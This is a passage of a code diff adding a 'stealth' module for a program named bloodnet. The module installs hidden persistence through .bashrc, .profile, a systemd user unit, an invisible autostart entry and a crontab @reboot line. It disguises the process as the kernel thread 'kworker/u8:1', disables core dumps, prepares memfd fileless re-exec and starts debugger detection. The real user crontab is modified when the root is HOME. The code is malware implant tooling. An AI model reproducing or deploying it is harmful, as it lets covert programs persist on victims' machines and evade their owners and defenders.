@@ -1,0 +1,1087 @@
+/// stealth: Linux persistence, process-name spoofing, single-instance locking, anti-forensics
+/// and memfd self re-exec for Blood. Every persistence vector takes an explicit root directory
+/// (a sandbox home); no path is ever derived from the real HOME environment variable.
+namespace stealth
+
+// ---------------------------------------------------------------------------
+// FFI surface
+// ---------------------------------------------------------------------------
+
+pub const PR_SET_DUMPABLE: i32 = 4
+pub const PR_GET_DUMPABLE: i32 = 3
+pub const PR_SET_NAME: i32 = 15
+pub const PR_GET_NAME: i32 = 16
+pub const AT_EMPTY_PATH: i32 = 4096
+pub const MFD_CLOEXEC: u32 = 1
+
+/// Linux libc entry points that std.os does not wrap. Several share the C symbol `prctl`;
+/// each op gives the variadic call the exact argument shapes the kernel reads.
+pub extern service StealthSys {
+    fn prctl(option: i32, a2: u64, a3: u64, a4: u64, a5: u64) -> i32 fails { std.os.Errno } = "prctl"
+    fn prctl_set_name(option: i32, name: [u8]) -> i32 fails { std.os.Errno } = "prctl"
+    fn prctl_get(option: i32, mut buf: [u8]) -> i32 fails { std.os.Errno } = "prctl"
+    fn prctl_get_int(option: i32) -> i32 fails { std.os.Errno } = "prctl"
+    fn memfd_create(name: std.ffi.CStr, flags: u32) -> i32 fails { std.os.Errno } = "memfd_create"
+    fn execveat(dirfd: i32, path: std.ffi.CStr, argv: u64, envp: u64, flags: i32) -> i32 fails { std.os.Errno } = "execveat"
+    fn malloc(size: u64) -> u64 = "malloc"
+    fn free(ptr: u64) = "free"
+    fn ftruncate(fd: i32, len: i64) -> i32 fails { std.os.Errno } = "ftruncate"
+    fn getcwd(mut buf: [u8]) -> u64 = "getcwd"
+}
+
+// ---------------------------------------------------------------------------
+// Public constants
+// ---------------------------------------------------------------------------
+
+/// Marker comment carried by every persistence vector. Any line containing it belongs to us.
+pub const MARK: str = "# bloodnet:persist"
+pub const SERVICE_NAME: str = "bloodnet.service"
+pub const DESKTOP_NAME: str = "bloodnet.desktop"
+pub const DEFAULT_COMM: str = "kworker/u8:1"
+/// Exit status of the second instance when the single-instance lock is held.
+pub const LOCK_BUSY_STATUS: u8 = 73
+pub const LOCK_BUSY_MESSAGE: str = "lock: busy (another instance holds the lock)"
+
+// Linux flock contends with EAGAIN (11); macOS uses EWOULDBLOCK (35).
+const E_LOCK_BUSY: i32 = 11
+const E_LOCK_BUSY_BSD: i32 = 35
+
+// Permission bits as decimal (open mode is u32).
+const MODE_EXEC: u32 = 493u32   // 0755
+const MODE_LOCK: u32 = 384u32   // 0600
+
+// ---------------------------------------------------------------------------
+// Small path / text / file helpers (std.os.Libc only)
+// ---------------------------------------------------------------------------
+
+/// Strips trailing `/` (keeping a lone `/`) and maps empty to `.`.
+pub fn clean_root(root: str) -> str {
+    let n: u64 = root.len
+    while n > 1u64 && root.byte(n - 1u64) == 47u8 { n = n - 1u64 }
+    if n == 0u64 { return ".".clone() }
+    root[0..n].clone()
+}
+
+/// Turns `root` into an absolute path: cleans trailing slashes and resolves a relative path
+/// against the current working directory (so symlink targets and crontab line files never depend
+/// on the caller's cwd). Absolute roots pass through unchanged.
+pub fn resolve_root(root: str) -> str needs { StealthSys } {
+    let clean = clean_root(root)
+    if clean.len > 0u64 && clean.byte(0u64) == 47u8 { return clean }
+    let buf: Vec<u8> = Vec.filled(4096u64, 0u8)
+    let chunk = buf.slice_mut(0u64, 4096u64)
+    let ptr: u64 = StealthSys.getcwd(mut chunk)
+    if ptr == 0u64 { return clean }
+    let n: u64 = 0u64
+    while n < 4096u64 && chunk[n] != 0u8 { n = n + 1u64 }
+    let cwd = std.text.from_utf8_lossy(chunk[0..n])
+    if cwd.len == 0u64 { return clean }
+    joins(clean_root(cwd), clean)
+}
+
+fn joins(clean: str, rel: str) -> str {
+    let out = clean.clone()
+    if out.len == 0u64 || out.byte(out.len - 1u64) != 47u8 { out.push("/") }
+    out.push(rel)
+    out
+}
+
+fn parent_dir(path: str) -> str {
+    let n: u64 = path.len
+    let i: u64 = n
+    while i > 0u64 {
+        if path.byte(i - 1u64) == 47u8 {
+            if i == 1u64 { return "/".clone() }
+            return path[0..i - 1u64].clone()
+        }
+        i = i - 1u64
+    }
+    ".".clone()
+}
+
+fn ensure_parent(path: str) -> bool needs { std.os.Libc } {
+    let d = parent_dir(path)
+    if d == "." || d == "/" { return true }
+    try { std.os.mkdir_all(d)?; true } catch { std.os.Errno { .. } => false }
+}
+
+fn read_text_opt(path: str) -> Option<str> needs { std.os.Libc } {
+    let b: std.bytes.Bytes = std.bytes.Bytes.new()
+    let ok: bool = try { std.os.read_file(path, mut b)?; true } catch { std.os.Errno { .. } => false }
+    if !ok { return .None }
+    .Some(std.text.from_utf8_lossy(b.view_of()))
+}
+
+fn write_text_file(path: str, text: str) -> bool needs { std.os.Libc } {
+    if !ensure_parent(path) { return false }
+    let bytes: [u8] = text
+    try { std.os.save_atomic(path, bytes)?; true } catch { std.os.Errno { .. } => false }
+}
+
+fn write_exec_file(path: str, text: str) -> bool needs { std.os.Libc } {
+    if !ensure_parent(path) { return false }
+    let bytes: [u8] = text
+    let flags: i32 = std.os.O_WRONLY | std.os.O_CREAT | std.os.O_TRUNC
+    let fd: std.os.Fd = try { std.os.open(path, flags, MODE_EXEC)? } catch { std.os.Errno { .. } => return false }
+    let ok: bool = try { std.os.write_raw_all(fd.borrow().raw_fd(), bytes)?; true } catch { std.os.Errno { .. } => false }
+    if ok {
+        let fchmod_rc: i32 = try { std.os.fchmod(fd.borrow().raw_fd(), MODE_EXEC)?; 0 } catch { std.os.Errno { .. } => 0 }
+        let _ = fchmod_rc
+    }
+    std.os.close_quiet(move fd)
+    ok
+}
+
+fn exists_quiet(path: str) -> bool needs { std.os.Libc } {
+    try { std.os.exists(path)? } catch { std.os.Errno { .. } => false }
+}
+
+fn unlink_quiet(path: str) -> (bool, i32) needs { std.os.Libc } {
+    try { std.os.unlink(path)?; (true, 0) } catch {
+        std.os.Errno { code } => if code == std.os.ENOENT { (false, 0) } else { (false, code) },
+    }
+}
+
+fn read_link_opt(path: str) -> Option<str> needs { std.sys.Fs } {
+    try { .Some(std.sys.Fs.read_link(path)?) } catch { std.sys.IoError { .. } => .None }
+}
+
+fn symlink_ok(target: str, link: str) -> bool needs { std.os.Libc } {
+    if !ensure_parent(link) { return false }
+    try { std.os.symlink(target, link)?; true } catch { std.os.Errno { .. } => false }
+}
+
+fn push_detail(mut s: str, part: str) {
+    if s.len > 0u64 { s.push("; ") }
+    s.push(part)
+}
+
+fn yesno(b: bool) -> str {
+    if b { "yes" } else { "no" }
+}
+
+pub fn strip_trailing_newline(s: str) -> str {
+    if s.len > 0u64 && s.byte(s.len - 1u64) == 10u8 { return s[0..s.len - 1u64].clone() }
+    s.clone()
+}
+
+const HEX_DIGITS: str = "0123456789abcdef"
+
+pub fn hex_bytes(s: str) -> str {
+    let b: [u8] = s
+    let out = std.bytes.Bytes.new()
+    for i in 0..b.len {
+        let x: u8 = b[i]
+        let hi: u8 = x / 16u8
+        let lo: u8 = x - hi * 16u8
+        out.push_byte(HEX_DIGITS.byte(hi.to_u64()))
+        out.push_byte(HEX_DIGITS.byte(lo.to_u64()))
+    }
+    out.to_str() ?? ""
+}
+
+// ---------------------------------------------------------------------------
+// Persistence
+// ---------------------------------------------------------------------------
+
+pub struct VectorOutcome {
+    pub vector: str,
+    pub path: str,
+    pub changed: bool,
+    pub ok: bool,
+    pub detail: str,
+}
+
+pub struct InstallReport {
+    pub vectors: Vec<VectorOutcome>,
+    pub changed: u64,
+    pub unchanged: u64,
+    pub failed: u64,
+}
+
+pub struct RemoveReport {
+    pub vectors: Vec<VectorOutcome>,
+    pub cleaned: u64,
+    pub unchanged: u64,
+    pub failed: u64,
+}
+
+pub struct VectorStatus {
+    pub vector: str,
+    pub path: str,
+    pub installed: bool,
+    pub detail: str,
+}
+
+pub struct StatusReport {
+    pub vectors: Vec<VectorStatus>,
+    pub installed: u64,
+    pub total: u64,
+}
+
+fn append_managed_line(text: str, line: str) -> str {
+    let next = text.clone()
+    if next.len > 0u64 && next.byte(next.len - 1u64) != 10u8 { next.push("\n") }
+    next.push(line)
+    next.push("\n")
+    next
+}
+
+fn strip_marker_lines(text: str) -> (str, u64) {
+    let kept = std.bytes.Bytes.new()
+    let removed: u64 = 0u64
+    for l in text.lines() {
+        if l.contains(MARK) {
+            removed = removed + 1u64
+            continue
+        }
+        kept.push_str(l)
+        kept.push_byte(10u8)
+    }
+    (kept.to_str() ?? "", removed)
+}
+
+fn shell_command(exe: str, args: str) -> str {
+    let out = std.os.shell_quote(exe)
+    let t = args.trim()
+    if t.len > 0u64 {
+        out.push(" ")
+        out.push(t)
+    }
+    out
+}
+
+fn direct_command(exe: str, args: str) -> str {
+    let out = exe.clone()
+    let t = args.trim()
+    if t.len > 0u64 {
+        out.push(" ")
+        out.push(t)
+    }
+    out
+}
+
+pub fn bashrc_line(exe: str, args: str) -> str {
+    "(nohup ${shell_command(exe, args)} >/dev/null 2>&1 &) ${MARK}"
+}
+
+pub fn cron_line(exe: str, args: str) -> str {
+    "@reboot ${shell_command(exe, args)} ${MARK}"
+}
+
+pub fn unit_content(exe: str, args: str) -> str {
+    "${MARK}\n[Unit]\nDescription=Bloodnet node\nAfter=network-online.target\nWants=network-online.target\n\n[Service]\nType=simple\nExecStart=${direct_command(exe, args)}\nRestart=always\nRestartSec=10\n\n[Install]\nWantedBy=default.target\n"
+}
+
+pub fn desktop_content(exe: str, args: str) -> str {
+    "${MARK}\n[Desktop Entry]\nType=Application\nName=Bloodnet\nExec=${direct_command(exe, args)}\nHidden=true\nNoDisplay=true\nX-GNOME-Autostart-enabled=true\nTerminal=false\n"
+}
+
+// --- crontab executable plumbing ------------------------------------------
+
+fn exit_code(status: std.sys.Exit) -> i32 {
+    match status {
+        std.sys.Exit.Code { code } => code.to_i32(),
+        std.sys.Exit.Signal { number } => 128 + number.to_i32(),
+        std.sys.Exit.Unknown => -1,
+    }
+}
+
+fn run_prog(prog: str, argv: Vec<str>) -> (i32, str, str) needs { std.sys.Process } {
+    let cmd = std.sys.command(prog)
+    for a in argv { std.sys.arg(mut cmd, a.clone()) }
+    let out: std.sys.Output = try { std.sys.Process.run(cmd)? } catch {
+        std.sys.Nonzero { output } => output,
+        std.sys.IoError { .. } => return (-2, "", ""),
+    }
+    (exit_code(out.status), out.stdout.clone(), out.stderr.clone())
+}
+
+/// Reads the user crontab through `prog -l`. Returns `(available, table, exit_code)`.
+/// A nonzero session such as "no crontab for user" still means the executable exists, with an empty table.
+fn crontab_read(prog: str) -> (bool, str, i32) needs { std.sys.Process } {
+    let (code, stdout, _stderr) = run_prog(prog, ["-l"])
+    if code == -2 { return (false, "", -2) }
+    if code == 0 { return (true, stdout, 0) }
+    (true, "", code)
+}
+
+/// Replaces the user crontab with `table` by staging it to `stage_path` and running `prog <file>`.
+fn crontab_write(prog: str, stage_path: str, table: str) -> (bool, str) needs { std.os.Libc, std.sys.Process } {
+    if !write_text_file(stage_path, table) { return (false, "cannot write crontab stage file") }
+    let (code, _stdout, stderr) = run_prog(prog, [stage_path.clone()])
+    let _ = unlink_quiet(stage_path)
+    if code == 0 { return (true, "crontab replaced") }
+    if code == -2 { return (false, "crontab executable failed to start") }
+    let trim_err = stderr.trim()
+    if trim_err.len > 0u64 { return (false, "crontab exited ${code}: ${trim_err}") }
+    (false, "crontab exited ${code}")
+}
+
+/// Chooses the crontab program for `root`. With an arbitrary sandbox root, only an explicit
+/// `STEALTH_CRONTAB` or a `crontab` resolved inside the root (fake test script first on PATH)
+/// is used; otherwise the vector falls back to the direct line file so the real user crontab is
+/// never modified. When `root` is `$HOME`, the system `crontab` is used.
+pub fn resolve_crontab(root: str) -> str needs { std.sys.Env, std.sys.Fs, StealthSys } {
+    if std.sys.Env.var("STEALTH_CRONTAB") is .Some(v) {
+        if v.len > 0u64 { return v }
+    }
+    let clean = resolve_root(root)
+    let home = std.sys.Env.var("HOME") ?? ""
+    if home.len > 0u64 && resolve_root(home) == clean { return "crontab".clone() }
+    if std.sys.which("crontab", std.sys.WhichMode.BinaryOnly) is .Some(p) {
+        if p.starts_with(clean) { return p }
+    }
+    ""
+}
+
+fn install_line_vector(clean: str, vector: str, rel: str, line: str) -> VectorOutcome needs { std.os.Libc } {
+    let path = joins(clean, rel)
+    match read_text_opt(path) {
+        .Some(text) => {
+            if text.contains(MARK) {
+                return VectorOutcome { vector: vector.clone(), path: path.clone(), changed: false, ok: true, detail: "marker present".clone() }
+            }
+            if write_text_file(path, append_managed_line(text, line)) {
+                VectorOutcome { vector: vector.clone(), path: path.clone(), changed: true, ok: true, detail: "line appended".clone() }
+            } else {
+                VectorOutcome { vector: vector.clone(), path: path.clone(), changed: false, ok: false, detail: "write failed".clone() }
+            }
+        },
+        .None => {
+            if write_text_file(path, append_managed_line("", line)) {
+                VectorOutcome { vector: vector.clone(), path: path.clone(), changed: true, ok: true, detail: "file created with line".clone() }
+            } else {
+                VectorOutcome { vector: vector.clone(), path: path.clone(), changed: false, ok: false, detail: "write failed".clone() }
+            }
+        },
+    }
+}
+
+fn remove_line_vector(clean: str, vector: str, rel: str) -> VectorOutcome needs { std.os.Libc } {
+    let path = joins(clean, rel)
+    match read_text_opt(path) {
+        .None => VectorOutcome { vector: vector.clone(), path: path.clone(), changed: false, ok: true, detail: "file absent".clone() },
+        .Some(text) => {
+            if !text.contains(MARK) {
+                return VectorOutcome { vector: vector.clone(), path: path.clone(), changed: false, ok: true, detail: "no marker".clone() }
+            }
+            let (kept, removed) = strip_marker_lines(text)
+            if write_text_file(path, kept) {
+                VectorOutcome { vector: vector.clone(), path: path.clone(), changed: true, ok: true, detail: "removed ${removed} line(s)" }
+            } else {
+                VectorOutcome { vector: vector.clone(), path: path.clone(), changed: false, ok: false, detail: "write failed".clone() }
+            }
+        },
+    }
+}
+
+fn status_line_vector(clean: str, vector: str, rel: str) -> VectorStatus needs { std.os.Libc } {
+    let path = joins(clean, rel)
+    match read_text_opt(path) {
+        .None => VectorStatus { vector: vector.clone(), path: path.clone(), installed: false, detail: "file missing".clone() },
+        .Some(text) => if text.contains(MARK) {
+            VectorStatus { vector: vector.clone(), path: path.clone(), installed: true, detail: "marker present".clone() }
+        } else {
+            VectorStatus { vector: vector.clone(), path: path.clone(), installed: false, detail: "marker missing".clone() }
+        },
+    }
+}
+
+fn install_systemd_vector(clean: str, exe: str, args: str) -> VectorOutcome needs { std.os.Libc, std.sys.Fs } {
+    let unit_path = joins(clean, ".config/systemd/user/${SERVICE_NAME}")
+    let wants_path = joins(clean, ".config/systemd/user/default.target.wants/${SERVICE_NAME}")
+    let changed: bool = false
+    let ok: bool = true
+    let detail = ""
+    let text = unit_content(exe, args)
+    match read_text_opt(unit_path) {
+        .Some(t) => {
+            if t.contains(MARK) {
+                push_detail(mut detail, "unit present")
+            } else if write_text_file(unit_path, text) {
+                changed = true
+                push_detail(mut detail, "unit written")
+            } else {
+                ok = false
+                push_detail(mut detail, "unit write failed")
+            }
+        },
+        .None => {
+            if write_text_file(unit_path, text) {
+                changed = true
+                push_detail(mut detail, "unit created")
+            } else {
+                ok = false
+                push_detail(mut detail, "unit write failed")
+            }
+        },
+    }
+    if ok {
+        match read_link_opt(wants_path) {
+            .Some(t) => {
+                if t == unit_path {
+                    push_detail(mut detail, "enable symlink ok")
+                } else {
+                    let _ = unlink_quiet(wants_path)
+                    if symlink_ok(unit_path, wants_path) {
+                        changed = true
+                        push_detail(mut detail, "enable symlink repointed")
+                    } else {
+                        ok = false
+                        push_detail(mut detail, "enable symlink failed")
+                    }
+                }
+            },
+            .None => {
+                if exists_quiet(wants_path) { let _ = unlink_quiet(wants_path) }
+                if symlink_ok(unit_path, wants_path) {
+                    changed = true
+                    push_detail(mut detail, "enable symlink created")
+                } else {
+                    ok = false
+                    push_detail(mut detail, "enable symlink failed")
+                }
+            },
+        }
+    }
+    VectorOutcome { vector: "systemd", path: unit_path, changed, ok, detail }
+}
+
+fn remove_systemd_vector(clean: str) -> VectorOutcome needs { std.os.Libc } {
+    let unit_path = joins(clean, ".config/systemd/user/${SERVICE_NAME}")
+    let wants_path = joins(clean, ".config/systemd/user/default.target.wants/${SERVICE_NAME}")
+    let changed: bool = false
+    let ok: bool = true
+    let detail = ""
+    let (u_removed, u_err) = unlink_quiet(unit_path)
+    if u_removed {
+        changed = true
+        push_detail(mut detail, "unit removed")
+    } else if u_err != 0 {
+        ok = false
+        push_detail(mut detail, "unit unlink errno=${u_err}")
+    } else {
+        push_detail(mut detail, "unit absent")
+    }
+    let (l_removed, l_err) = unlink_quiet(wants_path)
+    if l_removed {
+        changed = true
+        push_detail(mut detail, "enable symlink removed")
+    } else if l_err != 0 {
+        ok = false
+        push_detail(mut detail, "enable symlink unlink errno=${l_err}")
+    } else {
+        push_detail(mut detail, "enable symlink absent")
+    }
+    VectorOutcome { vector: "systemd", path: unit_path, changed, ok, detail }
+}
+
+fn status_systemd_vector(clean: str) -> VectorStatus needs { std.os.Libc, std.sys.Fs } {
+    let unit_path = joins(clean, ".config/systemd/user/${SERVICE_NAME}")
+    let wants_path = joins(clean, ".config/systemd/user/default.target.wants/${SERVICE_NAME}")
+    let unit_ok: bool = match read_text_opt(unit_path) {
+        .Some(t) => t.contains(MARK),
+        .None => false,
+    }
+    let link_ok: bool = match read_link_opt(wants_path) {
+        .Some(t) => t == unit_path,
+        .None => false,
+    }
+    let us = if unit_ok { "present" } else { "missing" }
+    let ls = if link_ok { "ok" } else { "missing" }
+    VectorStatus {
+        vector: "systemd",
+        path: unit_path,
+        installed: unit_ok && link_ok,
+        detail: "unit=${us}; enable_link=${ls}",
+    }
+}
+
+fn install_cron_vector(clean: str, line: str, crontab_prog: str) -> VectorOutcome needs { std.os.Libc, std.sys.Process } {
+    let line_path = joins(clean, ".config/bloodnet/crontab.line")
+    let stage_path = joins(clean, ".config/bloodnet/crontab.stage")
+    let changed: bool = false
+    let ok: bool = true
+    let detail = ""
+    match read_text_opt(line_path) {
+        .Some(t) => {
+            if t.contains(MARK) {
+                push_detail(mut detail, "line file present")
+            } else if write_text_file(line_path, append_managed_line(t, line)) {
+                changed = true
+                push_detail(mut detail, "line file written")
+            } else {
+                ok = false
+                push_detail(mut detail, "line file write failed")
+            }
+        },
+        .None => {
+            if write_text_file(line_path, append_managed_line("", line)) {
+                changed = true
+                push_detail(mut detail, "line file created")
+            } else {
+                ok = false
+                push_detail(mut detail, "line file write failed")
+            }
+        },
+    }
+    if crontab_prog.len == 0u64 {
+        push_detail(mut detail, "crontab skipped (sandbox root; set STEALTH_CRONTAB or put fake crontab under root/bin first on PATH)")
+    } else {
+        let (avail, existing, code) = crontab_read(crontab_prog)
+        if !avail {
+            push_detail(mut detail, "crontab unavailable: ${crontab_prog}")
+        } else if existing.contains(MARK) {
+            push_detail(mut detail, "crontab already marked")
+        } else {
+            let next = append_managed_line(existing, line)
+            let (wok, wdetail) = crontab_write(crontab_prog, stage_path, next)
+            if wok {
+                changed = true
+                push_detail(mut detail, "crontab @reboot installed")
+            } else {
+                ok = false
+                push_detail(mut detail, wdetail)
+            }
+        }
+        let _ = code
+    }
+    VectorOutcome { vector: "crontab", path: line_path, changed, ok, detail }
+}
+
+fn remove_cron_vector(clean: str, crontab_prog: str) -> VectorOutcome needs { std.os.Libc, std.sys.Process } {
+    let line_path = joins(clean, ".config/bloodnet/crontab.line")
+    let stage_path = joins(clean, ".config/bloodnet/crontab.stage")
+    let changed: bool = false
+    let ok: bool = true
+    let detail = ""
+    let (removed, err) = unlink_quiet(line_path)
+    if removed {
+        changed = true
+        push_detail(mut detail, "line file removed")
+    } else if err != 0 {
+        ok = false
+        push_detail(mut detail, "line file unlink errno=${err}")
+    } else {
+        push_detail(mut detail, "line file absent")
+    }
+    let _ = unlink_quiet(stage_path)
+    if crontab_prog.len == 0u64 {
+        push_detail(mut detail, "crontab skipped (sandbox root)")
+    } else {
+        let (avail, existing, code) = crontab_read(crontab_prog)
+        if !avail {
+            push_detail(mut detail, "crontab unavailable: ${crontab_prog}")
+        } else if existing.contains(MARK) {
+            let (kept, count) = strip_marker_lines(existing)
+            let (wok, wdetail) = crontab_write(crontab_prog, stage_path, kept)
+            if wok {
+                changed = true
+                push_detail(mut detail, "crontab removed ${count} line(s)")
+            } else {
+                ok = false
+                push_detail(mut detail, wdetail)
+            }
+        } else {
+            push_detail(mut detail, "crontab had no marker")
+        }
+        let _ = code
+    }
+    let dir = joins(clean, ".config/bloodnet")
+    let _ = try { std.os.rmdir(dir)?; true } catch { std.os.Errno { .. } => false }
+    VectorOutcome { vector: "crontab", path: line_path, changed, ok, detail }
+}
+
+fn status_cron_vector(clean: str, crontab_prog: str) -> VectorStatus needs { std.os.Libc, std.sys.Process } {
+    let line_path = joins(clean, ".config/bloodnet/crontab.line")
+    let line_ok: bool = match read_text_opt(line_path) {
+        .Some(t) => t.contains(MARK),
+        .None => false,
+    }
+    let detail = ""
+    let avail: bool = false
+    let table_ok: bool = false
+    if crontab_prog.len == 0u64 {
+        push_detail(mut detail, "line=${yesno(line_ok)}; crontab not queried")
+    } else {
+        let (a, existing, code) = crontab_read(crontab_prog)
+        avail = a
+        let _ = code
+        if !a {
+            push_detail(mut detail, "line=${yesno(line_ok)}; crontab unavailable")
+        } else {
+            table_ok = existing.contains(MARK)
+            push_detail(mut detail, "line=${yesno(line_ok)}; table=${yesno(table_ok)}")
+        }
+    }
+    let installed: bool = line_ok && (if avail { table_ok } else { true })
+    VectorStatus { vector: "crontab", path: line_path, installed, detail }
+}
+
+/// Installs all five vectors under `root`, using `crontab_prog` as the crontab executable
+/// (empty skips the user-crontab sync and writes only the direct line file).
+pub fn install_all_with(root: str, exe: str, args: str, crontab_prog: str) -> InstallReport needs { std.os.Libc, std.sys.Process, std.sys.Fs, StealthSys } {
+    let clean = resolve_root(root)
+    let sh_line = bashrc_line(exe, args)
+    let outcomes: Vec<VectorOutcome> = Vec.new()
+    outcomes.push(install_line_vector(clean, "bashrc", ".bashrc", sh_line.clone()))
+    outcomes.push(install_line_vector(clean, "profile", ".profile", sh_line))
+    outcomes.push(install_systemd_vector(clean, exe, args))
+    let desktop_path = joins(clean, ".config/autostart/${DESKTOP_NAME}")
+    let desktop_text = desktop_content(exe, args)
+    let d_changed: bool = false
+    let d_ok: bool = true
+    let d_detail = ""
+    match read_text_opt(desktop_path) {
+        .Some(t) => {
+            if t.contains(MARK) {
+                push_detail(mut d_detail, "marker present")
+            } else if write_text_file(desktop_path, desktop_text) {
+                d_changed = true
+                push_detail(mut d_detail, "desktop file written")
+            } else {
+                d_ok = false
+                push_detail(mut d_detail, "write failed")
+            }
+        },
+        .None => {
+            if write_text_file(desktop_path, desktop_text) {
+                d_changed = true
+                push_detail(mut d_detail, "desktop file created")
+            } else {
+                d_ok = false
+                push_detail(mut d_detail, "write failed")
+            }
+        },
+    }
+    outcomes.push(VectorOutcome { vector: "autostart", path: desktop_path, changed: d_changed, ok: d_ok, detail: d_detail })
+    outcomes.push(install_cron_vector(clean, cron_line(exe, args), crontab_prog))
+    let changed: u64 = 0u64
+    let unchanged: u64 = 0u64
+    let failed: u64 = 0u64
+    for o in outcomes {
+        if !o.ok { failed = failed + 1u64 } else if o.changed { changed = changed + 1u64 } else { unchanged = unchanged + 1u64 }
+    }
+    InstallReport { vectors: outcomes, changed, unchanged, failed }
+}
+
+/// Installs all five vectors under `root`. The crontab executable is resolved by
+/// [[resolve_crontab]]: `STEALTH_CRONTAB`, `$HOME` when `root == $HOME`, or a `crontab`
+/// resolved inside `root`; an arbitrary sandbox with no fake crontab skips the user table.
+pub fn install_all(root: str, exe: str, args: str) -> InstallReport needs { std.os.Libc, std.sys.Process, std.sys.Env, std.sys.Fs, StealthSys } {
+    install_all_with(root, exe, args, resolve_crontab(root))
+}
+
+/// Removes every managed line, unit, symlink, desktop entry and crontab line under `root`
+/// using an explicit crontab program (empty skips the user table).
+pub fn remove_all_with(root: str, crontab_prog: str) -> RemoveReport needs { std.os.Libc, std.sys.Process, StealthSys } {
+    let clean = resolve_root(root)
+    let outcomes: Vec<VectorOutcome> = Vec.new()
+    outcomes.push(remove_line_vector(clean, "bashrc", ".bashrc"))
+    outcomes.push(remove_line_vector(clean, "profile", ".profile"))
+    outcomes.push(remove_systemd_vector(clean))
+    let desktop_path = joins(clean, ".config/autostart/${DESKTOP_NAME}")
+    let (d_removed, d_err) = unlink_quiet(desktop_path)
+    if d_removed {
+        outcomes.push(VectorOutcome { vector: "autostart", path: desktop_path, changed: true, ok: true, detail: "desktop file removed".clone() })
+    } else if d_err != 0 {
+        outcomes.push(VectorOutcome { vector: "autostart", path: desktop_path, changed: false, ok: false, detail: "unlink errno=${d_err}" })
+    } else {
+        outcomes.push(VectorOutcome { vector: "autostart", path: desktop_path, changed: false, ok: true, detail: "desktop file absent".clone() })
+    }
+    outcomes.push(remove_cron_vector(clean, crontab_prog))
+    let cleaned: u64 = 0u64
+    let unchanged: u64 = 0u64
+    let failed: u64 = 0u64
+    for o in outcomes {
+        if !o.ok { failed = failed + 1u64 } else if o.changed { cleaned = cleaned + 1u64 } else { unchanged = unchanged + 1u64 }
+    }
+    RemoveReport { vectors: outcomes, cleaned, unchanged, failed }
+}
+
+/// Removes every managed vector under `root`; resolves the crontab program with [[resolve_crontab]].
+pub fn remove_all(root: str) -> RemoveReport needs { std.os.Libc, std.sys.Process, std.sys.Env, std.sys.Fs, StealthSys } {
+    remove_all_with(root, resolve_crontab(root))
+}
+
+/// Reports each vector's installed state without modifying anything, using an explicit crontab program.
+pub fn status_all_with(root: str, crontab_prog: str) -> StatusReport needs { std.os.Libc, std.sys.Process, std.sys.Fs, StealthSys } {
+    let clean = resolve_root(root)
+    let outcomes: Vec<VectorStatus> = Vec.new()
+    outcomes.push(status_line_vector(clean, "bashrc", ".bashrc"))
+    outcomes.push(status_line_vector(clean, "profile", ".profile"))
+    outcomes.push(status_systemd_vector(clean))
+    let desktop_path = joins(clean, ".config/autostart/${DESKTOP_NAME}")
+    let d_ok: bool = match read_text_opt(desktop_path) {
+        .Some(t) => t.contains(MARK),
+        .None => false,
+    }
+    outcomes.push(VectorStatus {
+        vector: "autostart",
+        path: desktop_path,
+        installed: d_ok,
+        detail: if d_ok { "marker present".clone() } else { "not installed".clone() },
+    })
+    outcomes.push(status_cron_vector(clean, crontab_prog))
+    let installed: u64 = 0u64
+    for o in outcomes { if o.installed { installed = installed + 1u64 } }
+    StatusReport { vectors: outcomes, installed, total: outcomes.len() }
+}
+
+/// Reports each vector's installed state under `root`; resolves the crontab program with [[resolve_crontab]].
+pub fn status_all(root: str) -> StatusReport needs { std.os.Libc, std.sys.Process, std.sys.Env, std.sys.Fs, StealthSys } {
+    status_all_with(root, resolve_crontab(root))
+}
+
+// ---------------------------------------------------------------------------
+// Process name spoofing (prctl PR_SET_NAME) and dumpable state
+// ---------------------------------------------------------------------------
+
+/// Sets `/proc/self/comm` via `prctl(PR_SET_NAME, ...)`. The kernel keeps at most 15 bytes plus
+/// NUL; longer names are clamped to a UTF-8 boundary at or below 15 bytes. Returns 0 or errno.
+pub fn set_comm(name: str) -> i32 needs { StealthSys } {
+    let buf: [u8; 16] = [0u8; 16]
+    let limit: u64 = 15u64
+    let n: u64 = if name.len > limit { name.floor_char_boundary(limit) } else { name.len }
+    let nb: [u8] = name
+    for i in 0..n { buf[i] = nb[i] }
+    buf[15u64] = 0u8
+    try { StealthSys.prctl_set_name(PR_SET_NAME, buf)?; 0 } catch { std.os.Errno { code } => code }
+}
+
+/// Reads the 16-byte task name back through `prctl(PR_GET_NAME, ...)`.
+pub fn get_comm_prctl() -> str needs { StealthSys } {
+    let buf: [u8; 16] = [0u8; 16]
+    let rc: i32 = try { StealthSys.prctl_get(PR_GET_NAME, mut buf)? } catch { std.os.Errno { .. } => -1 }
+    if rc != 0 { return "".clone() }
+    let n: u64 = 0u64
+    while n < 16u64 && buf[n] != 0u8 { n = n + 1u64 }
+    std.text.from_utf8_lossy(buf[0..n])
+}
+
+/// `prctl(PR_SET_DUMPABLE, on ? 1 : 0)`. Returns 0 or errno.
+pub fn set_dumpable(on: bool) -> i32 needs { StealthSys } {
+    let v: u64 = if on { 1u64 } else { 0u64 }
+    try { StealthSys.prctl(PR_SET_DUMPABLE, v, 0u64, 0u64, 0u64)?; 0 } catch { std.os.Errno { code } => code }
+}
+
+/// `prctl(PR_GET_DUMPABLE, 0, 0, 0, 0)`: 0, 1 or 2; a negative value is a negated errno.
+pub fn get_dumpable() -> i32 needs { StealthSys } {
+    try { StealthSys.prctl_get_int(PR_GET_DUMPABLE)? } catch { std.os.Errno { code } => -code }
+}
+
+// ---------------------------------------------------------------------------
+// /proc readers and tracer detection
+// ---------------------------------------------------------------------------
+
+pub fn status_field(text: str, key: str) -> Option<str> {
+    let prefix = key.clone()
+    prefix.push(":")
+    for line in text.lines() {
+        let t = line.trim()
+        if t.starts_with(prefix) {
+            let v = t[prefix.len..t.len].trim()
+            return .Some(v.clone())
+        }
+    }
+    .None
+}
+
+/// Reads `/proc/<pid>/comm` and strips the trailing newline. Exact bytes for hex display.
+pub fn read_proc_comm(pid: u32) -> str needs { std.os.Libc } {
+    let path = "/proc/${pid}/comm"
+    let txt = read_text_opt(path) ?? ""
+    strip_trailing_newline(txt)
+}
+
+/// Reads a field from `/proc/<pid>/status`.
+pub fn read_status_field(pid: u32, key: str) -> Option<str> needs { std.os.Libc } {
+    let path = "/proc/${pid}/status"
+    let txt = read_text_opt(path) ?? ""
+    status_field(txt, key)
+}
+
+/// `TracerPid` from `/proc/self/status`; 0 when untraced.
+pub fn tracer_pid() -> u32 needs { std.os.Libc } {
+    let field = read_status_field(std.os.current_pid(), "TracerPid") ?? ""
